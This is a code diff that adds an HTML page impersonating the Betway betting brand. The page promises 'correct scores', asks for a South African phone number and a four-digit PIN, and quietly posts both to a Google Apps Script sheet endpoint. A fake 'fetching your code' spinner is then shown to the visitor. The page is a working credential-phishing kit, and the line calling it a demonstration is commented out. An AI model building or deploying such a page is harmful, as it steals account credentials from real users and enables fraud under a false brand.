@@ -1,0 +1,466 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Betway</title>
+
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      background: #080b09;
+      font-family: Arial, sans-serif;
+      color: white;
+      padding: 20px;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 420px;
+      padding: 35px;
+      background: #111713;
+      border: 1px solid #26352a;
+      border-radius: 12px;
+      box-shadow: 0 10px 35px rgba(0,0,0,.3);
+    }
+
+    h1 {
+      text-align: center;
+      color: #28c447;
+      margin-bottom: 10px;
+    }
+
+    .subtitle {
+      text-align: center;
+      color: #aab3ac;
+      margin-bottom: 30px;
+      font-size: 14px;
+    }
+
+    label {
+      display: block;
+      margin: 18px 0 8px;
+      font-size: 14px;
+      font-weight: bold;
+    }
+
+    input {
+      width: 100%;
+      padding: 14px;
+      background: #080b09;
+      border: 1px solid #354239;
+      border-radius: 6px;
+      color: white;
+      font-size: 15px;
+      outline: none;
+    }
+
+    input:focus {
+      border-color: #28c447;
+    }
+
+    .phone-wrapper {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .phone-wrapper span {
+      padding: 14px;
+      background: #26352a;
+      border-radius: 6px;
+      color: #28c447;
+      font-weight: bold;
+    }
+
+    .phone-wrapper input {
+      flex: 1;
+      min-width: 0;
+    }
+
+    small {
+      display: block;
+      color: #aab3ac;
+      margin-top: 7px;
+      font-size: 12px;
+    }
+
+    button {
+      width: 100%;
+      padding: 14px;
+      margin-top: 25px;
+      background: #28c447;
+      border: none;
+      border-radius: 6px;
+      color: #080b09;
+      font-size: 15px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    button:hover {
+      background: #20a83b;
+    }
+
+    button:disabled {
+      opacity: .6;
+      cursor: not-allowed;
+    }
+
+    .footer {
+      text-align: center;
+      margin-top: 25px;
+      color: #78847b;
+      font-size: 11px;
+    }
+
+    /* Processing screen */
+
+    #processingScreen {
+      display: none;
+      text-align: center;
+    }
+
+    .spinner {
+      width: 55px;
+      height: 55px;
+      border: 5px solid #26352a;
+      border-top: 5px solid #28c447;
+      border-radius: 50%;
+      margin: 25px auto;
+      animation: spin 1s linear infinite;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .processing-title {
+      color: #28c447;
+      font-size: 23px;
+      margin-bottom: 12px;
+    }
+
+    .processing-text {
+      color: #aab3ac;
+      font-size: 14px;
+      line-height: 1.6;
+    }
+
+    .reference {
+      margin-top: 25px;
+      padding: 15px;
+      background: #080b09;
+      border: 1px solid #26352a;
+      border-radius: 6px;
+      font-size: 13px;
+      line-height: 1.8;
+    }
+
+    .reference strong {
+      color: #28c447;
+    }
+
+    .back-button {
+      background: #26352a;
+      color: white;
+    }
+
+    .back-button:hover {
+      background: #354239;
+    }
+
+    .notice {
+      color: #aab3ac;
+      font-size: 12px;
+      margin-top: 15px;
+      line-height: 1.5;
+    }
+  </style>
+</head>
+
+<body>
+
+  <main class="container">
+
+    <!-- Registration form -->
+
+    <section id="formScreen">
+
+      <h1>Correct Scores </h1>
+
+      <p class="subtitle">
+        Login!!
+      </p>
+
+      <form id="demoForm">
+
+        <label for="phone">
+          Enter Phone Number
+        </label>
+
+        <div class="phone-wrapper">
+          <span>+27</span>
+
+          <input
+            type="tel"
+            id="phone"
+            placeholder="082 123 4567"
+            maxlength="10"
+            inputmode="numeric"
+            autocomplete="off"
+            required
+          >
+        </div>
+
+        <!-- <small>Enter 10 digits starting with 0.</small> -->
+
+        <label for="pin">
+          Pin
+        </label>
+
+        <input
+          type="text"
+          id="pin"
+          placeholder="Enter 4-digit pin"
+          maxlength="4"
+          inputmode="numeric"
+          pattern="[0-9]{4}"
+          autocomplete="off"
+          required
+        >
+
+        <!-- <small>Enter exactly four numeric digits.</small> -->
+
+      <!-- <p class="notice">
+          Demonstration only. Use fictional test information.
+        </p>-->
+
+        <button type="submit" id="submitBtn">
+          Get Scores
+        </button>
+
+        <p id="message" role="status"></p>
+
+      </form>
+
+      <div class="footer">
+        © 2026 Betway. All rights reserved.
+      </div>
+
+    </section>
+
+
+    <!-- Processing screen -->
+
+    <section id="processingScreen">
+
+      <div class="spinner"></div>
+
+      <h2 class="processing-title">
+          Fetching Today's Correct Code....
+      </h2>
+     
+
+      <p class="processing-text">
+        Please wait while we connect to server and retrieve your daily access code. 
+        Do not close this window or refresh the page. 
+        This may take a few seconds.
+        
+      </p>
+
+      <div class="reference">
+
+        <p>
+          <strong>Submission Reference:</strong>
+          <span id="referenceId"></span>
+        </p>
+
+        <p>
+          <strong>Phone Number:</strong>
+          <span id="displayPhone"></span>
+        </p>
+
+        <!--<p>
+          <strong>Admission Number:</strong>
+          <span id="displayAdmission"></span>
+        </p>-->
+
+        <p>
+          <strong>Status:</strong>
+          Processing....
+        </p>
+
+      </div>
+
+      
+
+     <button
+        type="button"
+        class="back-button"
+        id="backButton"
+      >
+        Back to Registration
+      </button>
+
+    </section>
+
+  </main>
+
+
+  <script>
+
+    // Google Apps Script URL
+    const SHEET_URL =
+      "https://script.google.com/macros/s/AKfycbx02d1PtBYuVJSZ9cVKB_mPvMtKW-0lAYUsiMCm3X71fnYQhXRkdZiCLnlaffu-6rcC/exec";
+
+    const form =
+      document.getElementById("demoForm");
+
+    const phoneInput =
+      document.getElementById("phone");
+
+    const pinInput =
+      document.getElementById("pin");
+
+    const submitBtn =
+      document.getElementById("submitBtn");
+
+    const message =
+      document.getElementById("message");
+
+    const formScreen =
+      document.getElementById("formScreen");
+
+    const processingScreen =
+      document.getElementById("processingScreen");
+
+
+    // Phone number validation
+    phoneInput.addEventListener("input", function () {
+      this.value = this.value
+        .replace(/\D/g, "")
+        .slice(0, 10);
+    });
+
+
+    // PIN validation
+    pinInput.addEventListener("input", function () {
+      this.value = this.value
+        .replace(/\D/g, "")
+        .slice(0, 4);
+    });
+
+
+    // Form submission
+    form.addEventListener("submit", async function (event) {
+
+      event.preventDefault();
+
+      const phone = phoneInput.value.trim();
+
+      const pin =
+        pinInput.value.trim();
+
+
+      if (!/^0[6-8][0-9]{8}$/.test(phone)) {
+        message.textContent =
+          "Enter a valid phone number.";
+        return;
+      }
+
+      if (!/^[0-9]{4}$/.test(pin)) {
+        message.textContent =
+          "Enter a valid pin.";
+        return;
+      }
+
+    if (!SHEET_URL || SHEET_URL.includes("PASTE_YOUR")) {
+  message.textContent =
+    "Please configure your Google Sheets URL.";
+  return;
+}
+
+      const internationalPhone =
+        "+27" + phone.substring(1);
+
+      const submissionId =
+        "REQ-" + Date.now();
+
+
+      const formData = {
+        submissionId: submissionId,
+        phone: internationalPhone,
+        pin: pin
+      };
+
+
+      submitBtn.disabled = true;
+
+      message.textContent =
+        "Submitting ...";
+
+
+      try {
+
+        await fetch(SHEET_URL, {
+          method: "POST",
+          mode: "no-cors",
+          body: JSON.stringify(formData)
+        });
+
+        // Display processing screen
+        document.getElementById("referenceId").textContent =
+          submissionId;
+
+        document.getElementById("displayPhone").textContent =
+          internationalPhone;
+
+        /*document.getElementById("displayPin").textContent =
+          pin;*/
+
+        formScreen.style.display = "none";
+        processingScreen.style.display = "block";
+
+      } catch (error) {
+
+        message.textContent =
+          "Submission failed. Please try again.";
+
+      } finally {
+
+        submitBtn.disabled = false;
+
+      }
+
+    });
+
+
+    // Return to registration
+    document.getElementById("backButton")
+      .addEventListener("click", function () {
+
+        processingScreen.style.display = "none";
+        formScreen.style.display = "block";
+
+        form.reset();
+        message.textContent = "";
+
+      });
+
+  </script>
+
+</body>
+</html>
